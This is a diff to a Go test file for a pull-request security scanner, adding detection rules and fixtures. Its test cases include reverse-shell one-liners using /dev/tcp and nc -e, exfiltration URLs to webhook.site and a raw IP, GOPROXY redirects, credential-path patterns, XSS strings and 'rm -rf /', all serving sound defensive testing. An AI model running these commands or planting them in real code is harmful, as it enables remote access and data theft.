@@ -41,6 +41,59 @@ binary_extensions:
   - ".tar"
   - ".gz"
 
+media_extensions:
+  - ".png"
+  - ".jpg"
+  - ".jpeg"
+  - ".gif"
+  - ".svg"
+  - ".ico"
+  - ".webp"
+  - ".bmp"
+  - ".woff"
+  - ".woff2"
+  - ".ttf"
+  - ".otf"
+
+risky_file_patterns:
+  - ".env*"
+  - "*.pem"
+  - "*.key"
+  - "id_rsa*"
+  - ".npmrc"
+  - "Makefile"
+  - "package.json"
+
+editor_autorun_paths:
+  - ".vscode/**"
+  - ".devcontainer/**"
+  - ".husky/**"
+  - ".githooks/**"
+  - ".envrc"
+
+network_allowed_packages:
+  - "internal/webhook"
+  - "internal/measure"
+  - "internal/reference"
+  - "tools/prguard"
+
+allowed_secret_env_vars:
+  - "DATABASE_URL"
+  - "HORIZON_URL"
+  - "SELL_AMOUNT"
+  - "MEASURE_INTERVAL"
+  - "DEGRADED_LOSS_PCT"
+  - "UNUSABLE_LOSS_PCT"
+  - "REFERENCE_RATE_URL"
+  - "WEBHOOK_URL"
+  - "CORRIDORS_FILE"
+  - "LISTEN_ADDR"
+  - "CORS_ALLOWED_ORIGINS"
+  - "RATE_LIMIT_ENABLED"
+  - "RATE_LIMIT_RPS"
+  - "RATE_LIMIT_BURST"
+  - "TRUST_PROXY"
+
 allowed_hosts:
   - "discord.com"
   - "hooks.slack.com"
@@ -52,6 +105,13 @@ allowed_hosts:
   - "shields.io"
   - "stellar.org"
   - "stellar.expert"
+
+exfil_hosts:
+  - "webhook.site"
+  - "requestbin"
+  - "pastebin"
+  - "ngrok"
+  - "transfer.sh"
 
 exempt_authors:
   maintainers:
@@ -65,52 +125,86 @@ suspicious_patterns:
   - name: "go_mod_replace"
     regex: "(?m)^\\+.*replace\\s+.*=>"
     severity: "REVIEW"
+    file_scope: "code"
     notes: "replace directives in go.mod"
 
   - name: "os_exec"
     regex: "(?m)^\\+.*\"os/exec\""
     severity: "REVIEW"
+    file_scope: "code"
     notes: "executes system binaries"
 
   - name: "syscall"
     regex: "(?m)^\\+.*\"(?:syscall|golang\\.org/x/sys(?:/[a-z0-9_]+)*)\""
     severity: "REVIEW"
+    file_scope: "code"
     notes: "low-level OS calls"
 
   - name: "unsafe"
     regex: "(?m)^\\+.*\"unsafe\""
     severity: "REVIEW"
+    file_scope: "code"
     notes: "bypasses Go type safety"
 
   - name: "plugin"
     regex: "(?m)^\\+.*\"plugin\""
     severity: "REVIEW"
+    file_scope: "code"
     notes: "dynamic plugin loading"
 
   - name: "go_generate"
     regex: "(?m)^\\+\\s*//go:generate\\b"
     severity: "REVIEW"
+    file_scope: "code"
     notes: "code generation directive"
 
   - name: "shell_download"
     regex: "(?m)^\\+.*\\b(?:curl\\s+[^\n]*|wget\\s+[^\n]*|\\|\\s*(?:ba)?sh\\b|bash\\s+-c|sh\\s+-c)"
     severity: "REVIEW"
+    file_scope: "any"
     notes: "remote download or shell execution"
 
   - name: "long_encoded_blob"
     regex: "(?m)^\\+.*(?:\\b[A-Za-z0-9+/]{80,}={0,2}\\b|\\b[0-9a-fA-F]{80,}\\b)"
     severity: "REVIEW"
+    file_scope: "code"
     notes: "long base64 or hex encoded blob"
 
   - name: "sensitive_file_or_env_access"
     regex: "(?m)^\\+.*(?:(?:~|\\$HOME|/home/[^/\\s]+)/\\.ssh\\b|/\\.ssh/|\\.aws/(?:credentials|config)|/\\.aws\\b|\\.npmrc\\b|/etc/passwd\\b|os\\.Environ\\(\\))"
     severity: "REVIEW"
+    file_scope: "any"
     notes: "reads private credentials or environment dump"
 
   - name: "crypto_miner_keywords"
     regex: "(?i)(?m)^\\+.*\\b(?:stratum\\+(?:tcp|ssl)|cryptonight|xmrig|minergate|coinhive|monero|hashrate)\\b"
     severity: "REVIEW"
+    file_scope: "any"
     notes: "cryptominer keywords"
+
+  - name: "whitespace_hidden"
+    regex: "(?m)^\\+.*[ \t]{40,}\\S"
+    severity: "REVIEW"
+    file_scope: "code"
+    notes: "non-whitespace token hidden after 40+ spaces or tabs"
+
+  - name: "build_tricks"
+    regex: "(?m)^\\+.*(?:\bimport\\s+\"C\"|#cgo\\b|//go:linkname\\b|//go:embed\\b)"
+    severity: "REVIEW"
+    file_scope: "code"
+    notes: "CGo or compiler tricks"
+
+  - name: "reverse_shell"
+    regex: "(?m)^\\+.*(?:/dev/tcp/|\\bnc\\s+-e\\b|bash\\s+-i\\s+>&|\\bmkfifo\\b|\\bsocat\\b)"
+    severity: "REVIEW"
+    file_scope: "any"
+    notes: "reverse shell signature"
+
+  - name: "dependency_redirect"
+    regex: "(?m)^\\+.*(?:(?:export\\s+)?(?:GOFLAGS|GOPROXY|GONOSUMDB|GOINSECURE|GOPRIVATE)\\s*=|os\\.Setenv\\(\\s*\"(?:GOFLAGS|GOPROXY|GONOSUMDB|GOINSECURE|GOPRIVATE)\")"
+    severity: "REVIEW"
+    file_scope: "any"
+    notes: "dependency redirection"
 `
 	tmpFile := filepath.Join(os.TempDir(), "test_policy.yml")
 	_ = os.WriteFile(tmpFile, []byte(policyYAML), 0o600)
@@ -738,5 +832,825 @@ func TestUnlabeledEventReevaluatesAndFailsReview(t *testing.T) {
 	}
 	if result.Approved {
 		t.Fatalf("expected Approved to be false when security-reviewed is unlabeled, got true")
+	}
+}
+
+func TestPRGuardV2Rules_FiringAndNonFiring(t *testing.T) {
+	policy := getTestPolicy()
+	defaultPR := PRMetadata{
+		Number: 42,
+		Title:  "feat: update logic",
+		Body:   "Fixes #100",
+		Author: "untrusted-dev",
+	}
+
+	tests := []struct {
+		name           string
+		rule           string
+		files          []PRFile
+		expectedAction Action
+		expectFinding  bool
+	}{
+		// 1. hidden_unicode
+		{
+			name: "1a. hidden_unicode bidi firing (BLOCK)",
+			rule: "hidden_unicode",
+			files: []PRFile{
+				{
+					Filename: "main.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+var x = \"\u202e evil\"\n",
+				},
+			},
+			expectedAction: ActionBlock,
+			expectFinding:  true,
+		},
+		{
+			name: "1b. hidden_unicode zero-width firing in code (REVIEW)",
+			rule: "hidden_unicode",
+			files: []PRFile{
+				{
+					Filename: "pkg/calc.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+var x\u200b = 10\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "1c. hidden_unicode harmless ASCII non-firing",
+			rule: "hidden_unicode",
+			files: []PRFile{
+				{
+					Filename: "pkg/calc.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+var x = 10\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+		{
+			name: "1d. hidden_unicode emoji ZWJ in documentation non-firing",
+			rule: "hidden_unicode",
+			files: []PRFile{
+				{
+					Filename: "README.md",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+Documentation emoji sequence: 👨\u200d👩\u200d👧\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 2. very_long_line
+		{
+			name: "2a. very_long_line in code file firing (REVIEW)",
+			rule: "very_long_line",
+			files: []PRFile{
+				{
+					Filename: "internal/service.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+" + strings.Repeat("A", 1005) + "\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "2b. very_long_line in markdown non-firing",
+			rule: "very_long_line",
+			files: []PRFile{
+				{
+					Filename: "docs/architecture.md",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+" + strings.Repeat("B", 1005) + "\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+		{
+			name: "2c. very_long_line in testdata non-firing",
+			rule: "very_long_line",
+			files: []PRFile{
+				{
+					Filename: "testdata/sample.json",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+" + strings.Repeat("C", 1005) + "\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 3. whitespace_hidden
+		{
+			name: "3a. whitespace_hidden firing (REVIEW)",
+			rule: "whitespace_hidden",
+			files: []PRFile{
+				{
+					Filename: "pkg/eval.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+var x = 1" + strings.Repeat(" ", 45) + "hiddenPayload()\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "3b. whitespace_hidden normal indent non-firing",
+			rule: "whitespace_hidden",
+			files: []PRFile{
+				{
+					Filename: "pkg/eval.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+        return 42\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 4. build_tricks
+		{
+			name: "4a. build_tricks import C firing (REVIEW)",
+			rule: "build_tricks",
+			files: []PRFile{
+				{
+					Filename: "pkg/native.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+import \"C\"\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "4b. build_tricks //go:embed firing (REVIEW)",
+			rule: "build_tricks",
+			files: []PRFile{
+				{
+					Filename: "pkg/asset.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+//go:embed secret.key\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "4c. build_tricks standard imports non-firing",
+			rule: "build_tricks",
+			files: []PRFile{
+				{
+					Filename: "pkg/normal.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+import \"fmt\"\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 5. unexpected_network
+		{
+			name: "5a. unexpected_network outside allowed packages firing (REVIEW)",
+			rule: "unexpected_network",
+			files: []PRFile{
+				{
+					Filename: "internal/store/db.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+resp, err := http.Get(\"https://api.frankfurter.dev\")\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "5b. unexpected_network inside allowed packages non-firing",
+			rule: "unexpected_network",
+			files: []PRFile{
+				{
+					Filename: "internal/webhook/dispatcher.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+resp, err := http.Post(\"https://discord.com\", \"application/json\", nil)\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 6. secret_env_read
+		{
+			name: "6a. secret_env_read unapproved secret name firing (REVIEW)",
+			rule: "secret_env_read",
+			files: []PRFile{
+				{
+					Filename: "cmd/fairway/main.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+tok := os.Getenv(\"AWS_SECRET_ACCESS_KEY\")\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "6b. secret_env_read approved env var non-firing",
+			rule: "secret_env_read",
+			files: []PRFile{
+				{
+					Filename: "cmd/fairway/main.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+url := os.Getenv(\"DATABASE_URL\")\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+		{
+			name: "6c. secret_env_read non-secret env var non-firing",
+			rule: "secret_env_read",
+			files: []PRFile{
+				{
+					Filename: "cmd/fairway/main.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+addr := os.Getenv(\"LISTEN_ADDR\")\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 7. risky_files
+		{
+			name: "7a. risky_files added .env.local firing (REVIEW)",
+			rule: "risky_files",
+			files: []PRFile{
+				{
+					Filename:  ".env.local",
+					Status:    "added",
+					Additions: 1,
+					Patch:     "@@ -0,0 +1,1 @@\n+FOO=bar\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "7b. risky_files added id_rsa.pub firing (REVIEW)",
+			rule: "risky_files",
+			files: []PRFile{
+				{
+					Filename:  "keys/id_rsa.pub",
+					Status:    "added",
+					Additions: 1,
+					Patch:     "@@ -0,0 +1,1 @@\n+ssh-rsa ...\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "7c. risky_files added executable script firing (REVIEW)",
+			rule: "risky_files",
+			files: []PRFile{
+				{
+					Filename:  "scripts/deploy.sh",
+					Status:    "added",
+					Mode:      "100755",
+					Additions: 1,
+					Patch:     "@@ -0,0 +1,1 @@\n+#!/bin/sh\necho hi\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "7d. risky_files added regular go file non-firing",
+			rule: "risky_files",
+			files: []PRFile{
+				{
+					Filename:  "pkg/calc.go",
+					Status:    "added",
+					Additions: 1,
+					Patch:     "@@ -0,0 +1,1 @@\n+package pkg\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 8. editor_autorun
+		{
+			name: "8a. editor_autorun added .vscode/settings.json firing (REVIEW)",
+			rule: "editor_autorun",
+			files: []PRFile{
+				{
+					Filename:  ".vscode/settings.json",
+					Status:    "added",
+					Additions: 1,
+					Patch:     "@@ -0,0 +1,1 @@\n+{}\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "8b. editor_autorun modified .husky/pre-commit firing (REVIEW)",
+			rule: "editor_autorun",
+			files: []PRFile{
+				{
+					Filename:  ".husky/pre-commit",
+					Status:    "modified",
+					Additions: 1,
+					Patch:     "@@ -1,1 +1,2 @@\n+echo run\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "8c. editor_autorun regular source non-firing",
+			rule: "editor_autorun",
+			files: []PRFile{
+				{
+					Filename:  "src/worker.go",
+					Status:    "added",
+					Additions: 1,
+					Patch:     "@@ -0,0 +1,1 @@\n+package src\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 9. reverse_shell
+		{
+			name: "9a. reverse_shell /dev/tcp firing (REVIEW)",
+			rule: "reverse_shell",
+			files: []PRFile{
+				{
+					Filename: "run.sh",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "9b. reverse_shell nc -e firing (REVIEW)",
+			rule: "reverse_shell",
+			files: []PRFile{
+				{
+					Filename: "run.sh",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+nc -e /bin/sh 192.168.1.1 8080\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "9c. reverse_shell normal socket mention non-firing",
+			rule: "reverse_shell",
+			files: []PRFile{
+				{
+					Filename: "pkg/net.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+// connect establishes a regular connection\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 10. exfil_hosts
+		{
+			name: "10a. exfil_hosts webhook.site firing (REVIEW)",
+			rule: "exfil_hosts",
+			files: []PRFile{
+				{
+					Filename: "pkg/client.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+const target = \"https://webhook.site/abc-123\"\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "10b. exfil_hosts raw IPv4 firing (REVIEW)",
+			rule: "exfil_hosts",
+			files: []PRFile{
+				{
+					Filename: "pkg/client.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+const target = \"http://198.51.100.42/log\"\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "10c. exfil_hosts allowed host non-firing",
+			rule: "exfil_hosts",
+			files: []PRFile{
+				{
+					Filename: "pkg/client.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+const target = \"https://api.frankfurter.dev/v1/latest\"\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+		{
+			name: "10d. exfil_hosts localhost non-firing",
+			rule: "exfil_hosts",
+			files: []PRFile{
+				{
+					Filename: "pkg/client.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+const target = \"http://127.0.0.1:8080/metrics\"\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 11. disguised_assets
+		{
+			name: "11a. disguised_assets added image png firing (REVIEW)",
+			rule: "disguised_assets",
+			files: []PRFile{
+				{
+					Filename:  "static/logo.png",
+					Status:    "added",
+					Additions: 5,
+					Patch:     "@@ -0,0 +1,5 @@\n+raw image data\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "11b. disguised_assets added font woff2 firing (REVIEW)",
+			rule: "disguised_assets",
+			files: []PRFile{
+				{
+					Filename:  "static/font.woff2",
+					Status:    "added",
+					Additions: 5,
+					Patch:     "@@ -0,0 +1,5 @@\n+font binary\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "11c. disguised_assets modified png non-firing",
+			rule: "disguised_assets",
+			files: []PRFile{
+				{
+					Filename:  "static/logo.png",
+					Status:    "modified",
+					Additions: 5,
+					Patch:     "@@ -1,1 +1,5 @@\n+updated data\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+
+		// 12. dependency_redirect
+		{
+			name: "12a. dependency_redirect GOPROXY direct firing (REVIEW)",
+			rule: "dependency_redirect",
+			files: []PRFile{
+				{
+					Filename: "build.sh",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+export GOPROXY=direct\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "12b. dependency_redirect os.Setenv GOPRIVATE firing (REVIEW)",
+			rule: "dependency_redirect",
+			files: []PRFile{
+				{
+					Filename: "pkg/env.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+os.Setenv(\"GOPRIVATE\", \"*\")\n",
+				},
+			},
+			expectedAction: ActionReview,
+			expectFinding:  true,
+		},
+		{
+			name: "12c. dependency_redirect normal variable non-firing",
+			rule: "dependency_redirect",
+			files: []PRFile{
+				{
+					Filename: "pkg/env.go",
+					Status:   "modified",
+					Patch:    "@@ -1,1 +1,2 @@\n+proxyConfig := \"standard\"\n",
+				},
+			},
+			expectedAction: ActionInfo,
+			expectFinding:  false,
+		},
+	}
+
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			res := Evaluate(policy, defaultPR, tc.files)
+			if res.Action != tc.expectedAction {
+				t.Fatalf("expected action %s, got %s (summary: %s)", tc.expectedAction, res.Action, res.Summary)
+			}
+			foundRule := false
+			for _, f := range res.Findings {
+				if f.Rule == tc.rule {
+					foundRule = true
+					break
+				}
+			}
+			if tc.expectFinding && !foundRule {
+				t.Fatalf("expected finding for rule %s, findings were: %+v", tc.rule, res.Findings)
+			}
+			if !tc.expectFinding && foundRule {
+				t.Fatalf("did not expect finding for rule %s, but got one: %+v", tc.rule, res.Findings)
+			}
+		})
+	}
+}
+
+func TestRobustnessEdgeCases(t *testing.T) {
+	policy := getTestPolicy()
+	pr := PRMetadata{
+		Number: 42,
+		Title:  "feat: edge case handling",
+		Body:   "Fixes #101",
+		Author: "untrusted-dev",
+	}
+
+	t.Run("empty patch", func(t *testing.T) {
+		files := []PRFile{
+			{
+				Filename:  "pkg/empty.go",
+				Status:    "modified",
+				Additions: 0,
+				Patch:     "",
+			},
+		}
+		// Empty patch on modified file triggers missing-patch review without crash
+		res := Evaluate(policy, pr, files)
+		if res.Action != ActionReview {
+			t.Fatalf("expected ActionReview for empty patch, got %s", res.Action)
+		}
+	})
+
+	t.Run("huge patch", func(t *testing.T) {
+		var hugeSB strings.Builder
+		hugeSB.WriteString("@@ -0,0 +1,50000 @@\n")
+		for i := 0; i < 5000; i++ {
+			hugeSB.WriteString("+var x = 1\n")
+		}
+		files := []PRFile{
+			{
+				Filename:  "pkg/huge.go",
+				Status:    "added",
+				Additions: 5000,
+				Patch:     hugeSB.String(),
+			},
+		}
+		// Max changed lines exceeded should trigger review safely
+		res := Evaluate(policy, pr, files)
+		if res.Action != ActionReview {
+			t.Fatalf("expected ActionReview for huge patch, got %s", res.Action)
+		}
+	})
+
+	t.Run("invalid UTF-8 bytes", func(t *testing.T) {
+		invalidBytes := "@@ -0,0 +1,3 @@\n+line with invalid utf8: \xff\xfe\xfd\x80\x81\n"
+		files := []PRFile{
+			{
+				Filename:  "pkg/invalid_utf8.go",
+				Status:    "modified",
+				Additions: 1,
+				Patch:     invalidBytes,
+			},
+		}
+		// Should parse and evaluate without panic
+		res := Evaluate(policy, pr, files)
+		if res.Action != ActionInfo {
+			t.Fatalf("expected ActionInfo for invalid UTF-8 with no malicious tokens, got %s", res.Action)
+		}
+	})
+}
+
+func TestCommentSanitizationHostileInputs(t *testing.T) {
+	tests := []struct {
+		name     string
+		input    string
+		maxLen   int
+		mustNot  []string
+		mustHave []string
+	}{
+		{
+			name:     "neutralize live mentions",
+			input:    "Hello @everyone and @admin and @gofairway/core",
+			maxLen:   100,
+			mustNot:  []string{"@everyone", "@admin", "@gofairway/core"},
+			mustHave: []string{"@\u200beveryone", "@\u200badmin"},
+		},
+		{
+			name:     "neutralize live issue references",
+			input:    "Related to #123 and #4567",
+			maxLen:   100,
+			mustNot:  []string{"#123", "#4567"},
+			mustHave: []string{"#\u200b123", "#\u200b4567"},
+		},
+		{
+			name:     "escape HTML injection",
+			input:    "<script>alert('xss')</script><img src=x onerror=alert(1)>",
+			maxLen:   100,
+			mustNot:  []string{"<script>", "</script>", "<img"},
+			mustHave: []string{"&lt;script&gt;", "&lt;img"},
+		},
+		{
+			name:     "neutralize live URLs",
+			input:    "Check https://malicious.com/payload and http://evil.com",
+			maxLen:   100,
+			mustNot:  []string{"https://", "http://"},
+			mustHave: []string{"hxxps://", "hxxp://"},
+		},
+		{
+			name:     "escape markdown formatting and table breakers",
+			input:    "`rm -rf /` | column | [click here](https://evil.com)",
+			maxLen:   100,
+			mustNot:  []string{"`", "| column |", "[click here]"},
+			mustHave: []string{"'rm -rf /'", "\\| column \\|", "\\[click here\\]"},
+		},
+		{
+			name:     "truncate long hostile input",
+			input:    strings.Repeat("Z", 300),
+			maxLen:   50,
+			mustNot:  []string{strings.Repeat("Z", 55)},
+			mustHave: []string{strings.Repeat("Z", 50) + "..."},
+		},
+	}
+
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			output := SanitizeCommentText(tc.input, tc.maxLen)
+			for _, not := range tc.mustNot {
+				if strings.Contains(output, not) {
+					t.Fatalf("sanitized output contains disallowed sequence %q: %s", not, output)
+				}
+			}
+			for _, have := range tc.mustHave {
+				if !strings.Contains(output, have) {
+					t.Fatalf("sanitized output missing expected sequence %q: %s", have, output)
+				}
+			}
+		})
+	}
+
+	// Verify FormatComment with hostile PR author and title
+	hostilePR := PRMetadata{
+		Number: 99,
+		Author: "evil-user<script>alert(1)</script>@everyone",
+		Title:  "#1 Hacked title [click](https://evil.com)",
+	}
+	blockResult := Result{
+		Action:  ActionBlock,
+		Reasons: []string{"<script>bad</script> @admin in .github/workflows/ci.yml"},
+	}
+	comment := FormatComment(blockResult, hostilePR, "https://github.com/gofairway/fairway/CONTRIBUTING.md")
+	if strings.Contains(comment, "@everyone") {
+		t.Fatalf("comment contains live @everyone: %s", comment)
+	}
+	if strings.Contains(comment, "<script>") {
+		t.Fatalf("comment contains unescaped <script>: %s", comment)
+	}
+}
+
+func TestCommitStatusOutcomes(t *testing.T) {
+	var receivedState string
+	var receivedContext string
+	var receivedDesc string
+
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if strings.Contains(r.URL.Path, "/statuses/") {
+			var body map[string]string
+			if err := json.NewDecoder(r.Body).Decode(&body); err != nil {
+				w.WriteHeader(http.StatusBadRequest)
+				return
+			}
+			receivedState = body["state"]
+			receivedContext = body["context"]
+			receivedDesc = body["description"]
+			w.WriteHeader(http.StatusCreated)
+			return
+		}
+		w.WriteHeader(http.StatusNotFound)
+	}))
+	defer ts.Close()
+
+	client := NewGitHubClient(ts.URL, "dummy-token")
+	ctx := context.Background()
+
+	// 1. Success status
+	err := client.PostCommitStatus(ctx, "gofairway", "fairway", "sha123", "success", "PR Guard: all checks passed", "")
+	if err != nil {
+		t.Fatalf("post success status: %v", err)
+	}
+	if receivedState != "success" || receivedContext != "PR Guard" {
+		t.Fatalf("unexpected status payload: state=%s, context=%s", receivedState, receivedContext)
+	}
+
+	// 2. Failure status
+	err = client.PostCommitStatus(ctx, "gofairway", "fairway", "sha123", "failure", "PR Guard: security review required", "")
+	if err != nil {
+		t.Fatalf("post failure status: %v", err)
+	}
+	if receivedState != "failure" || receivedContext != "PR Guard" {
+		t.Fatalf("unexpected failure payload: state=%s", receivedState)
+	}
+
+	// 3. Error status
+	err = client.PostCommitStatus(ctx, "gofairway", "fairway", "sha123", "error", "PR Guard: tool failed to read PR", "")
+	if err != nil {
+		t.Fatalf("post error status: %v", err)
+	}
+	if receivedState != "error" || receivedContext != "PR Guard" {
+		t.Fatalf("unexpected error payload: state=%s", receivedState)
+	}
+
+	// 4. Description length capped at 140 chars
+	longDesc := strings.Repeat("Very long description text that exceeds github 140 character limit. ", 5)
+	err = client.PostCommitStatus(ctx, "gofairway", "fairway", "sha123", "failure", longDesc, "")
+	if err != nil {
+		t.Fatalf("post long desc status: %v", err)
+	}
+	if len([]rune(receivedDesc)) > 140 {
+		t.Fatalf("expected description length <= 140, got %d", len([]rune(receivedDesc)))
+	}
+}
+
+func TestOpenPRListingAndSweep(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if strings.HasSuffix(r.URL.Path, "/pulls") {
+			prs := []githubPRAPIResponse{
+				{
+					Number: 10,
+					Title:  "Add docs",
+					Body:   "Fixes #10",
+					User: struct {
+						Login string `json:"login"`
+					}{Login: "docs-contributor"},
+					Head: struct {
+						SHA string `json:"sha"`
+					}{SHA: "headsha10"},
+				},
+				{
+					Number: 11,
+					Title:  "Suspicious PR",
+					Body:   "Fixes #11",
+					User: struct {
+						Login string `json:"login"`
+					}{Login: "untrusted"},
+					Head: struct {
+						SHA string `json:"sha"`
+					}{SHA: "headsha11"},
+				},
+			}
+			_ = json.NewEncoder(w).Encode(prs)
+			return
+		}
+		w.WriteHeader(http.StatusOK)
+	}))
+	defer ts.Close()
+
+	client := NewGitHubClient(ts.URL, "dummy-token")
+	prs, err := client.ListOpenPRs(context.Background(), "gofairway", "fairway", 100)
+	if err != nil {
+		t.Fatalf("ListOpenPRs failed: %v", err)
+	}
+	if len(prs) != 2 {
+		t.Fatalf("expected 2 PRs, got %d", len(prs))
+	}
+	if prs[0].Number != 10 || prs[0].HeadSHA != "headsha10" {
+		t.Fatalf("unexpected PR 0: %+v", prs[0])
+	}
+	if prs[1].Number != 11 || prs[1].HeadSHA != "headsha11" {
+		t.Fatalf("unexpected PR 1: %+v", prs[1])
 	}
 }
